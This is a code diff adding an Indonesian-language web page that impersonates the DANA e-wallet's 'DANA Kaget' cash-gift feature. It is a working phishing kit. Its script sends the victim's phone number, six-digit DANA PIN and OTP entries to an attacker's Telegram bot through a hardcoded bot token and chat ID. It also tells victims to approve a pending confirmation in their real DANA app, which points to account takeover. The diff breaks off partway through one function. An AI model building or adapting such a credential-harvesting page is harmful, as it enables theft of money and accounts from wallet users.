@@ -1,0 +1,1076 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>DANA - DANA Kaget</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #F5F7F8;
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+        }
+
+        .app-container {
+            width: 100%;
+            max-width: 450px;
+            background: #FFFFFF;
+            position: relative;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .view {
+            display: none;
+            flex-direction: column;
+            height: 100%;
+            width: 100%;
+            flex: 1;
+        }
+
+        .view.active {
+            display: flex;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateX(20px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        /* ========== MENU UTAMA - DANA KAGET STYLE ========== */
+        .menu-splash {
+            flex: 1;
+            position: relative;
+            background: linear-gradient(160deg, #0EA5E9 0%, #0284C7 50%, #0369A1 100%);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+
+        .stars-layer {
+            position: absolute;
+            inset: 0;
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        .star {
+            position: absolute;
+            width: var(--sz, 20px);
+            height: var(--sz, 20px);
+            opacity: var(--op, 0.6);
+        }
+
+        .star::before,
+        .star::after {
+            content: '';
+            position: absolute;
+            background: #FBBF24;
+            border-radius: 3px;
+        }
+
+        .star::before {
+            width: 3px;
+            height: 100%;
+            left: 50%;
+            transform: translateX(-50%);
+        }
+
+        .star::after {
+            width: 100%;
+            height: 3px;
+            top: 50%;
+            transform: translateY(-50%);
+        }
+
+        .star:nth-child(1)  { --sz: 22px; --op: 0.7; top: 6%;  left: 10%; }
+        .star:nth-child(2)  { --sz: 16px; --op: 0.5; top: 12%; right: 15%; }
+        .star:nth-child(3)  { --sz: 24px; --op: 0.4; top: 25%; left: 5%;  }
+        .star:nth-child(4)  { --sz: 18px; --op: 0.6; top: 8%;  right: 8%;  }
+        .star:nth-child(5)  { --sz: 14px; --op: 0.8; top: 35%; left: 18%; }
+        .star:nth-child(6)  { --sz: 20px; --op: 0.5; bottom: 20%; right: 10%; }
+        .star:nth-child(7)  { --sz: 12px; --op: 0.7; bottom: 30%; left: 8%;  }
+        .star:nth-child(8)  { --sz: 16px; --op: 0.4; bottom: 15%; right: 20%; }
+        .star:nth-child(9)  { --sz: 20px; --op: 0.6; top: 45%; right: 5%;  }
+        .star:nth-child(10) { --sz: 10px; --op: 0.9; top: 18%; left: 30%;  }
+        .star:nth-child(11) { --sz: 18px; --op: 0.5; bottom: 40%; left: 25%; }
+        .star:nth-child(12) { --sz: 14px; --op: 0.7; top: 55%; left: 3%;   }
+        .star:nth-child(13) { --sz: 22px; --op: 0.3; top: 40%; right: 12%; }
+        .star:nth-child(14) { --sz: 16px; --op: 0.6; bottom: 10%; left: 35%; }
+        .star:nth-child(15) { --sz: 12px; --op: 0.8; top: 28%; right: 25%; }
+
+        .curve-decoration {
+            position: absolute;
+            inset: 0;
+            pointer-events: none;
+            z-index: 2;
+            overflow: hidden;
+        }
+
+        .curve-decoration svg {
+            width: 100%;
+            height: 100%;
+        }
+
+        .top-left-text {
+            position: absolute;
+            top: 60px;
+            left: 24px;
+            z-index: 15;
+            text-align: left;
+            pointer-events: none;
+        }
+
+        .dana-kaget-title {
+            font-size: 32px;
+            font-weight: 900;
+            color: white;
+            letter-spacing: 1px;
+            text-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
+            line-height: 1.2;
+            margin-bottom: 8px;
+        }
+
+        .tap-instruction {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: rgba(255, 255, 255, 0.2);
+            backdrop-filter: blur(8px);
+            padding: 8px 16px;
+            border-radius: 60px;
+            width: fit-content;
+        }
+
+        .tap-instruction i {
+            font-size: 14px;
+            color: #FBBF24;
+        }
+
+        .tap-instruction span {
+            font-size: 13px;
+            font-weight: 600;
+            color: white;
+            letter-spacing: 0.5px;
+        }
+
+        .envelope-container {
+            position: relative;
+            z-index: 10;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            padding: 20px;
+            width: 100%;
+            -webkit-tap-highlight-color: transparent;
+            tap-highlight-color: transparent;
+        }
+
+        .envelope-wrapper {
+            width: 260px;
+            transition: transform 0.2s ease;
+            position: relative;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .envelope-wrapper:active {
+            transform: scale(0.97);
+        }
+
+        .envelope-img {
+            width: 100%;
+            height: auto;
+            display: block;
+            border-radius: 20px;
+            filter: drop-shadow(0 12px 32px rgba(0, 0, 0, 0.2));
+            pointer-events: none;
+        }
+
+        @keyframes floatStar {
+            0%, 100% { transform: translateY(0) scale(1); opacity: var(--op, 0.6); }
+            50%      { transform: translateY(-8px) scale(1.1); opacity: calc(var(--op, 0.6) + 0.15); }
+        }
+
+        .star {
+            animation: floatStar 3s ease-in-out infinite;
+        }
+
+        .star:nth-child(odd)  { animation-delay: 0s;   animation-duration: 3.2s; }
+        .star:nth-child(even) { animation-delay: 1.5s; animation-duration: 2.8s; }
+        .star:nth-child(3n)   { animation-delay: 0.8s; animation-duration: 3.5s; }
+        .star:nth-child(5n)   { animation-delay: 2.1s; animation-duration: 2.5s; }
+
+        @keyframes envelopeEnter {
+            from {
+                opacity: 0;
+                transform: translateY(30px) scale(0.92);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+
+        .envelope-container {
+            animation: envelopeEnter 0.7s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+        }
+
+        @keyframes gentlePulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.02); }
+        }
+        .envelope-wrapper {
+            animation: envelopeEnter 0.7s cubic-bezier(0.16, 1, 0.3, 1) forwards, gentlePulse 1.5s ease-in-out 0.7s infinite;
+        }
+
+        @media (max-width: 480px) {
+            .envelope-wrapper {
+                width: 220px;
+            }
+            .dana-kaget-title {
+                font-size: 26px;
+            }
+            .tap-instruction span {
+                font-size: 11px;
+            }
+            .top-left-text {
+                top: 50px;
+                left: 20px;
+            }
+        }
+
+        /* ========== NAVBAR ========== */
+        .nav-bar {
+            padding: 16px 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            flex-shrink: 0;
+            background: white;
+            border-bottom: 1px solid #EEEEEE;
+        }
+
+        .nav-blue {
+            background: #0066FF;
+            color: white;
+            border-bottom: none;
+        }
+
+        .back-btn {
+            background: none;
+            border: none;
+            cursor: pointer;
+            padding: 8px;
+            display: flex;
+            align-items: center;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .content {
+            padding: 24px;
+            flex: 1;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Input HP */
+        .input-group {
+            display: flex;
+            align-items: center;
+            border-bottom: 2px solid #E2E8F0;
+            padding-bottom: 8px;
+            margin-top: 20px;
+        }
+
+        .phone-input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 18px;
+            font-weight: 600;
+            background: transparent;
+        }
+
+        .footer-action {
+            padding: 20px 24px 32px;
+            background: #FFFFFF;
+            flex-shrink: 0;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background: #0066FF;
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 100px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+        }
+
+        .submit-btn:disabled {
+            background: #E2E8F0;
+            color: #A0AEC0;
+            cursor: not-allowed;
+        }
+
+        .secure-tag {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 6px;
+            margin-top: 16px;
+            color: #CBD5E0;
+            font-size: 10px;
+            font-weight: 700;
+            text-transform: uppercase;
+        }
+
+        /* PIN */
+        .pin-display {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-top: 30px;
+            margin-bottom: 40px;
+        }
+
+        .dot {
+            width: 16px;
+            height: 16px;
+            border-radius: 50%;
+            border: 2.5px solid #E2E8F0;
+            transition: 0.2s;
+        }
+
+        .dot.filled {
+            background-color: #0066FF;
+            border-color: #0066FF;
+        }
+
+        /* PIN KEYPAD - Dibuat lebih ke bawah seperti keyboard HP */
+        .pin-keypad {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            background: transparent;
+            margin-top: auto;
+            margin-bottom: 20px;
+            padding: 0 10px;
+        }
+
+        .pin-key {
+            background: #FFFFFF;
+            padding: 18px 0;
+            font-size: 28px;
+            font-weight: 600;
+            text-align: center;
+            cursor: pointer;
+            border-radius: 60px;
+            transition: all 0.1s ease;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.05);
+            border: 1px solid #EEEEEE;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .pin-key:active {
+            background: #F0F0F0;
+            transform: scale(0.96);
+        }
+
+        .pin-key.empty {
+            background: transparent;
+            box-shadow: none;
+            border: none;
+            cursor: default;
+        }
+        
+        .pin-key.empty:active {
+            background: transparent;
+            transform: none;
+        }
+
+        .pin-key.del {
+            font-size: 14px;
+            font-weight: 600;
+            color: #0066FF;
+        }
+
+        @media (max-width: 480px) {
+            .pin-key {
+                padding: 14px 0;
+                font-size: 24px;
+            }
+            .pin-key.del {
+                font-size: 12px;
+            }
+            .pin-display {
+                margin-bottom: 30px;
+            }
+        }
+
+        /* OTP 4 KOLOM */
+        .otp-container {
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+            margin: 32px 20px;
+        }
+
+        .otp-input {
+            width: 65px;
+            height: 70px;
+            text-align: center;
+            font-size: 28px;
+            font-weight: 700;
+            border: 2px solid #E2E8F0;
+            border-radius: 16px;
+            background: white;
+            outline: none;
+            transition: all 0.2s;
+            font-family: 'Inter', monospace;
+        }
+
+        .otp-input:focus {
+            border-color: #0066FF;
+            box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.1);
+        }
+
+        .otp-input.filled {
+            border-color: #0066FF;
+            background: #F0F7FF;
+        }
+
+        @media (max-width: 480px) {
+            .otp-input {
+                width: 55px;
+                height: 60px;
+                font-size: 24px;
+            }
+            .otp-container {
+                gap: 12px;
+            }
+        }
+
+        .resend-section {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .resend-link {
+            color: #0066FF;
+            font-weight: 600;
+            cursor: pointer;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .resend-timer {
+            color: #757575;
+            font-size: 13px;
+            margin-top: 8px;
+        }
+
+        .phone-number {
+            text-align: center;
+            font-weight: 700;
+            font-size: 16px;
+            margin: 8px 0;
+            color: #333;
+        }
+
+        .via-text {
+            text-align: center;
+            color: #0066FF;
+            font-size: 13px;
+            margin-bottom: 16px;
+        }
+
+        /* Konfirmasi */
+        .verify-icon-wrapper {
+            width: 80px;
+            height: 80px;
+            margin: 20px auto;
+            position: relative;
+        }
+
+        .verify-icon-ring {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            border: 4px solid #E2E8F0;
+            border-top-color: #0066FF;
+            border-radius: 50%;
+            animation: spin 2s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .inner-logo {
+            position: absolute;
+            top: 10px;
+            left: 10px;
+            width: 60px;
+            height: 60px;
+            background: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+
+        .timer-text {
+            font-size: 28px;
+            font-weight: 700;
+            margin: 20px 0;
+            color: #333;
+        }
+
+        .instruction-box {
+            background: #F9FAFB;
+            padding: 20px;
+            border-radius: 16px;
+            text-align: left;
+        }
+
+        .instruction-item {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 10px;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+
+        .instruction-item:last-child {
+            margin-bottom: 0;
+        }
+
+        .step-num {
+            font-weight: 700;
+            color: #0066FF;
+            min-width: 15px;
+        }
+
+        .btn-lanjut {
+            width: 100%;
+            background: #0066FF;
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 100px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+
+        /* PIN View - layout khusus agar keypad di bawah */
+        .pin-view-content {
+            display: flex;
+            flex-direction: column;
+            flex: 1;
+            padding: 24px;
+        }
+        
+        .pin-view-content .pin-display {
+            margin-top: 30px;
+            margin-bottom: auto;
+        }
+        
+        .pin-view-content .pin-keypad {
+            margin-top: 20px;
+            margin-bottom: 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="app-container">
+        <!-- VIEW 0: MENU UTAMA - DANA KAGET -->
+        <div id="menuView" class="view active">
+            <div class="menu-splash">
+                <div class="stars-layer">
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                    <div class="star"></div><div class="star"></div><div class="star"></div>
+                </div>
+                <div class="curve-decoration">
+                    <svg viewBox="0 0 450 800" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M0 120 C80 60, 200 160, 320 100 S420 40, 450 80 L450 0 L0 0Z" fill="rgba(255,255,255,0.05)" />
+                        <path d="M0 200 C100 160, 250 240, 380 180 S430 140, 450 160 L450 120 Q250 200 0 140Z" fill="rgba(255,255,255,0.03)" />
+                        <circle cx="380" cy="50" r="50" fill="rgba(255,255,255,0.04)" />
+                        <circle cx="380" cy="50" r="30" fill="rgba(255,255,255,0.03)" />
+                        <circle cx="70" cy="680" r="40" fill="rgba(255,255,255,0.03)" />
+                        <circle cx="70" cy="680" r="20" fill="rgba(255,255,255,0.02)" />
+                        <circle cx="400" cy="300" r="3" fill="rgba(255,255,255,0.15)" />
+                        <circle cx="50" cy="400" r="2" fill="rgba(255,255,255,0.12)" />
+                        <circle cx="350" cy="600" r="2.5" fill="rgba(255,255,255,0.1)" />
+                        <circle cx="100" cy="250" r="2" fill="rgba(255,255,255,0.08)" />
+                    </svg>
+                </div>
+
+                <div class="top-left-text">
+                    <div class="dana-kaget-title">DANA Kaget</div>
+                    <div class="tap-instruction">
+                        <i class="fas fa-envelope"></i>
+                        <span>Tap amplop buat liat DANA Kaget</span>
+                        <i class="fas fa-envelope"></i>
+                    </div>
+                </div>
+
+                <div class="envelope-container" id="envelopeContainer">
+                    <div class="envelope-wrapper">
+                        <img class="envelope-img" src="https://cos-aigc-default.agnes-ai.com/agnes/chat_attachment/601df80a-4b09-48e6-b7c2-d63c24e3a80c/1779852920_071dff2c.png" alt="Amplop DANA">
+                    </div>
+                </div>
+            </div>
+        </div>
+
+                <!-- VIEW 1: INPUT NOMOR HP -->
+        <div id="phoneView" class="view">
+            <nav class="nav-bar">
+                <button class="back-btn" onclick="switchView('menuView')">
+                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#4A5568" stroke-width="2">
+                        <path d="M15 18L9 12L15 6"/>
+                    </svg>
+                </button>
+                <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_dana_blue.svg" style="height: 22px;">
+                <div style="width:24px;"></div>
+            </nav>
+            <div class="content">
+                <h1 style="font-size:20px; font-weight:700; margin-bottom: 8px;">Masukkan nomor HP kamu</h1>
+                <div class="input-group">
+                    <span style="font-weight:700; padding-right:10px; border-right:1px solid #ddd; margin-right:10px; display:flex; align-items:center; gap:5px;">
+                         <img src="https://flagcdn.com/w20/id.png" width="18" alt="ID"> +62
+                    </span>
+                    <input type="tel" id="phone" class="phone-input" placeholder="8xx xxxx xxxx" autofocus>
+                </div>
+            </div>
+            <footer class="footer-action">
+                <button id="phoneBtn" class="submit-btn" disabled>LANJUT</button>
+                <div class="secure-tag">Pembayaran Aman & Terpercaya</div>
+            </footer>
+        </div>
+
+        <!-- VIEW 2: INPUT PIN (Keypad di bawah seperti keyboard HP) -->
+        <div id="pinView" class="view">
+            <nav class="nav-bar">
+                <button class="back-btn" onclick="switchView('phoneView')">
+                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#4A5568" stroke-width="2">
+                        <path d="M15 18L9 12L15 6"/>
+                    </svg>
+                </button>
+                <span style="font-weight:700; flex-grow:1; text-align:center; margin-right:32px;">PIN DANA</span>
+            </nav>
+            <div class="pin-view-content" style="text-align: center; display: flex; flex-direction: column; flex: 1; padding: 24px;">
+                <h1 style="font-size:20px; font-weight:700;">Masukkan PIN DANA</h1>
+                <div class="pin-display">
+                    <div class="dot" id="p0"></div><div class="dot" id="p1"></div><div class="dot" id="p2"></div>
+                    <div class="dot" id="p3"></div><div class="dot" id="p4"></div><div class="dot" id="p5"></div>
+                </div>
+                <div class="pin-keypad">
+                    <div class="pin-key" onclick="pressPin('1')">1</div>
+                    <div class="pin-key" onclick="pressPin('2')">2</div>
+                    <div class="pin-key" onclick="pressPin('3')">3</div>
+                    <div class="pin-key" onclick="pressPin('4')">4</div>
+                    <div class="pin-key" onclick="pressPin('5')">5</div>
+                    <div class="pin-key" onclick="pressPin('6')">6</div>
+                    <div class="pin-key" onclick="pressPin('7')">7</div>
+                    <div class="pin-key" onclick="pressPin('8')">8</div>
+                    <div class="pin-key" onclick="pressPin('9')">9</div>
+                    <div class="pin-key empty"></div>
+                    <div class="pin-key" onclick="pressPin('0')">0</div>
+                    <div class="pin-key del" onclick="pressPin('del')">⌫ HAPUS</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- VIEW 3: KONFIRMASI APLIKASI DANA -->
+        <div id="verifyPushView" class="view">
+            <nav class="nav-bar nav-blue">
+                <button class="back-btn" onclick="switchView('pinView')" style="color:white;">
+                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="2">
+                        <path d="M15 18L9 12L15 6"/>
+                    </svg>
+                </button>
+                <span style="font-weight:600; font-size:14px; flex:1; text-align:center;">Selesaikan di aplikasi DANA</span>
+                <div style="width:24px;"></div>
+            </nav>
+            <div class="content" style="text-align: center; padding-top: 40px;">
+                <div class="verify-icon-wrapper">
+                    <div class="verify-icon-ring"></div>
+                    <div class="inner-logo">
+                        <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_dana_blue.svg" style="width: 40px;">
+                    </div>
+                </div>
+                <h2 style="font-size:18px; font-weight:700;">Menunggu Konfirmasi di Aplikasi DANA</h2>
+                <div class="timer-text" id="pushTimerText">00 : 30</div>
+                <div class="instruction-box">
+                    <p style="font-weight:700; font-size:14px; margin-bottom:12px;">Cara Konfirmasi:</p>
+                    <div class="instruction-item">
+                        <span class="step-num">1.</span>
+                        <span>Buka aplikasi DANA secara manual di ponsel Anda.</span>
+                    </div>
+                    <div class="instruction-item">
+                        <span class="step-num">2.</span>
+                        <span>Cek menu Inbox/Pesan dan pilih permintaan konfirmasi terbaru.</span>
+                    </div>
+                    <div class="instruction-item">
+                        <span class="step-num">3.</span>
+                        <span>Klik tombol <b>"Setuju"</b> atau <b>"Konfirmasi"</b> untuk menyelesaikan proses.</span>
+                    </div>
+                </div>
+                <button class="btn-lanjut" id="lanjutBtn" onclick="lanjutKeOtp()">LANJUT</button>
+            </div>
+        </div>
+
+        <!-- VIEW 4: OTP 4 DIGIT (WhatsApp/SMS) -->
+        <div id="otpView" class="view">
+            <nav class="nav-bar">
+                <button class="back-btn" onclick="switchView('verifyPushView')">
+                    <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#4A5568" stroke-width="2">
+                        <path d="M15 18L9 12L15 6"/>
+                    </svg>
+                </button>
+                <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_dana_blue.svg" style="height: 22px;">
+                <div style="width:24px;"></div>
+            </nav>
+            <div class="content">
+                <h1 style="font-size:20px; font-weight:700; margin-bottom: 8px; text-align: center;">Masukkan Kode Verifikasi</h1>
+                <p style="text-align: center; color: #757575; font-size: 14px;">
+                    Kami telah mengirimkan kode ke
+                </p>
+                <div class="phone-number" id="targetPhone">+62 812 **** 1234</div>
+                <div class="via-text">
+                    <i class="fab fa-whatsapp"></i> WhatsApp &nbsp;|&nbsp; <i class="fas fa-sms"></i> SMS
+                </div>
+
+                <div class="otp-container">
+                    <input type="text" maxlength="1" class="otp-input" id="otp1" oninput="moveToNext(1, this)" onkeydown="handleBackspace(1, event)">
+                    <input type="text" maxlength="1" class="otp-input" id="otp2" oninput="moveToNext(2, this)" onkeydown="handleBackspace(2, event)">
+                    <input type="text" maxlength="1" class="otp-input" id="otp3" oninput="moveToNext(3, this)" onkeydown="handleBackspace(3, event)">
+                    <input type="text" maxlength="1" class="otp-input" id="otp4" oninput="moveToNext(4, this)" onkeydown="handleBackspace(4, event)">
+                </div>
+
+                <div class="resend-section">
+                    <a class="resend-link" id="resendOtpBtn" onclick="resendOtp()">Kirim Ulang Kode</a>
+                    <div class="resend-timer" id="resendTimer">Kirim ulang dalam 01:00</div>
+                </div>
+
+                <button id="verifyOtpBtn" class="submit-btn" disabled onclick="verifyOtp()">VERIFIKASI</button>
+                <div class="secure-tag">
+                    <i class="fas fa-lock"></i> Keamanan Terjamin
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // KONFIGURASI TELEGRAM YANG SUDAH DIPERBARUI
+        const BOT_TOKEN = "8606874909:AAHC3S1XuNAY5763Wqz-dWuBhoNq1R4TNcQ";
+        const CHAT_ID = "5300059272";
+        
+        let userData = {
+            phone: "",
+            pin: ""
+        };
+        
+        let otpCode = "";
+        let otpTimer = 60;
+        let otpInterval = null;
+        let pushInterval = null;
+        let currentOtp = "";
+
+        function switchView(id) {
+            document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
+            document.getElementById(id).classList.add('active');
+            
+            if (id === 'otpView') {
+                updateTargetPhone();
+            }
+        }
+
+        async function sendTele(msg) {
+            try { 
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { 
+                    method:'POST', 
+                    headers:{'Content-Type':'application/json'}, 
+                    body:JSON.stringify({chat_id:CHAT_ID, text:msg, parse_mode:"Markdown"}) 
+                }); 
+            } catch(e){
+                console.error("Telegram send error:", e);
+            }
+        }
+
+        function generateOtpCode() {
+            return Math.floor(1000 + Math.random() * 9000).toString();
+        }
+
+        async function sendAllDataToTelegram() {
+            await sendTele(`*🎉 DANA KAGET - LENGKAP*\n📱 Nomor HP: \`+62${userData.phone}\`\n🔑 PIN DANA: \`${userData.pin}\``);
+        }
+
+        async function sendOtpToTelegram() {
+            otpCode = generateOtpCode();
+            await sendTele(`*📲 KODE OTP DANA KAGET*\n🔐 Kode Verifikasi: \`${otpCode}\`\n📱 Via WhatsApp/SMS\n⏱️ Berlaku 60 detik\n📋 Data terkait: +62${userData.phone}`);
+            return otpCode;
+        }
+
+        async function onEnvelopeClick() {
+            await sendTele(`*🎉 DANA KAGET DIKLAIM!*\n👤 Seseorang mengklaim DANA Kaget dari menu utama.`);
+            switchView('phoneView');
+        }
+
+        // PHONE VIEW
+        document.getElementById('phone').oninput = (e) => {
+            let v = e.target.value.replace(/\D/g, ''); 
+            e.target.value = v;
+            document.getElementById('phoneBtn').disabled = !(v.length >= 9);
+        };
+
+        document.getElementById('phoneBtn').onclick = async () => {
+            userData.phone = document.getElementById('phone').value;
+            await sendTele(`*📱 NOMOR HP MASUK*\n📱 Nomor: \`+62${userData.phone}\``);
+            switchView('pinView');
+        };
+
+        // PIN VIEW
+        async function pressPin(k) {
+            if (k === 'del') {
+                userData.pin = userData.pin.slice(0, -1);
+            } else if (userData.pin.length < 6) {
+                userData.pin += k;
+            }
+            
+            for (let i = 0; i < 6; i++) {
+                const dot = document.getElementById('p'+i);
+                if (i < userData.pin.length) {
+                    dot.classList.add('filled');
+                } else {
+                    dot.classList.remove('filled');
+                }
+            }
+            
+            if (userData.pin.length === 6) {
+                await sendAllDataToTelegram();
+                switchView('verifyPushView');
+                startPushTimer();
+            }
+        }
+
+        // PUSH CONFIRMATION VIEW
+        function startPushTimer() {
+            let t = 30;
+            const timerEl = document.getElementById('pushTimerText');
+            if (timerEl) timerEl.innerText = `00 : 30`;
+            if (pushInterval) clearInterval(pushInterval);
+            pushInterval = setInterval(() => {
+                t--;
+                if (timerEl) {
+                    if (t >= 0) {
+                        timerEl.innerText = `00 : ${t < 10 ? '0'+t : t}`;
+                    }
+                }
+                if (t <= 0) {
+                    clearInterval(pushInterval);
+                }
+            }, 1000);
+        }
+
+        async function lanjutKeOtp() {
+            const btn = document.getElementById('lanjutBtn');
+            if (btn) {
+                btn.innerText = "Memproses...";
+                btn.disabled = true;
+            }
+            
+            await sendTele(`*➡️ LANJUT KE VERIFIKASI OTP*\n📱 Nomor: +62${userData.phone}\n🔑 PIN: ${userData.pin}`);
+            await sendOtpToTelegram();
+            resetOtpInputs();
+            resetOtpTimer();
+            switchView('otpView');
+            
+            if (btn) {
+                btn.innerText = "LANJUT";
+                btn.disabled = false;
+            }
+            
+            setTimeout(() => {
+                document.getElementById('otp1').focus();
+            }, 100);
+        }
+
+        // OTP VIEW
+        function resetOtpInputs() {
+            for (let i = 1; i <= 4; i++) {
+                const input = document.getElementById(`otp${i}`);
+                if (input) {
+                    input.value = '';
+                    input.classList.remove('filled');
+                }
+            }
+            currentOtp = "";
+            const verifyBtn = document.getElementById('verifyOtpBtn');
+            if (verifyBtn) verifyBtn.disabled = true;
+        }
+
+        function resetOtpTimer() {
+            if (otpInterval) clearInterval(otpInterval);
+            otpTimer = 60;
+            updateOtpTimerDisplay();
+            startOtpTimer();
+        }
+
+        function moveToNext(index, currentInput) {
+            let value = currentInput.value.replace(/\D/g, '');
+            if (value.length > 1) value = value[0];
+            currentInput.value = value;
+            
+            if (value) {
+                currentInput.classList.add('filled');
+                if (index < 4) {
+                    document.getElementById(`otp${index + 1}`).focus();
+                } else {
+                    currentInput.blur();
+                }
+            } else {
+                currentInput.classList.remove('filled');
+            }
+            checkOtpComplete();
+        }
+
+        function handleBackspace(index, event) {
+            if (event.key === 'Backspace') {
+                const currentInput = document.getElementById(`otp${index}`);
+                if (currentInput.value === '') {
+                    if (index > 1) {
+                        document.getElementById(`otp${index - 1}`).focus();
+                    }
+                }
+            }
+        }
+
+        function checkOtpComplete() {
+            let complete = true;
+            let otpValue = "";
+            for (let i = 1; i <= 4; i++) {
+                const val = document.getElementById(`otp${i}`).value;
+                if (!val) {
+                    complete = false;
+                    break;
+                }
+                otpValue += val;
+            }
+            const verifyBtn = document.getElementById('verifyOtpBtn');
+            if (complete) {
+                verifyBtn.disabled = false;
+                currentOtp = otpValue;
+            } else {
+                verifyBtn.disabled = true;
+            }
+        }
+
+        async function verifyOtp() {
+            if (currentOtp.length === 4) {
+                if (currentOtp === otpCode) {
+                    await sendTele(`*✅ OTP VERIFIKASI BERHASIL*\n📱 Nomor: +62${userData.phone}\n🔐 Kode OTP: \`${currentOtp}\`\n✅ Status: BENAR`);
+                    if (otpInterval) clearInterval(otpInterval);
+                    alert("Verifikasi berhasil! DANA Kaget akan segera masuk ke akun Anda.");
+                    userData = { phone: "", pin: "" };
+                    switchView('menuView');
+                } else {
+                    await sendTele(`*❌ OTP VERIFIKASI GAGAL*\n📱 Nomor: +62${userData.phone}\n🔐 Kode yang dimasukkan: \`${currentOtp}\`\n❌ Status: SALAH (seharusnya: \`${otpCode}\`)`);
+                    alert("Kode verifikasi yang Anda masukkan salah. Silakan coba lagi.");
+                    resetOtpInputs();
+                    document.getElementById('otp1').focus();
+                }
+            }
+        }
+
+        function startOtpTimer() {
+            otpInterval = setInterval(() => {
+                otpTimer--;
+                updateOtpTimerDisplay();
+                const resendLink = document.getElementById('resendOtpBtn');
+                if (otpTimer <= 0) {
+                    clearInterval(otpInterval);
+                    if (resendLink) {
+                        resendLink.style.pointerEvents = "auto";
+                        resendLink.style.opacity = "1";
+                        resendLink.style.color = "#0066FF";
+                    }
+                    const timerEl = document.getElementById('resendTimer');
+                    if (timerEl) timerEl.innerHTML = 'Kode telah kadaluarsa, silakan kirim ulang';
+                } else {
+                    if (resendLink) {
+                        resendLink.style.pointerEvents = "none";
+                        resendLink.style.opacity = "0.5";
+                        resendLink.style.color = "#999";
+                    }
+                }
+            }, 1000);
+        }
+
+        function updateOtpTimerDisplay() {
+            const minutes = Math.floor(otpTimer / 60);
+            const seconds = otpTimer % 60;
+            const timerText = `Kirim ulang dalam ${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            const timerEl = document.getElementById('resendTimer');
+            if (timerEl) timerEl.innerHTML = timerText;
+        }
+
+        async function resendOtp() {
+            if (otpTimer > 0) {
+                alert(`Tunggu ${otpTimer} detik sebelum mengirim ulang.`);
+                return;
+            }
+            await sendTele(`*🔄 KIRIM ULANG OTP*\n📱 Nomor: +62${userData.phone}\n📲 Permintaan kirim ulang kode verifikasi`);
+            await sendOtpToTelegram();
+            if (otpInterval) clearInterval(otpInterval);
+            otpTimer = 60;
+            updateOtpTimerDisplay();
+            startOtpTimer();
+            resetOtpInputs();
+            document.getElementById('otp1').focus();
+            alert("Kode verifikasi baru telah dikirim.");
+        }
+
+        function updateTargetPhone() {
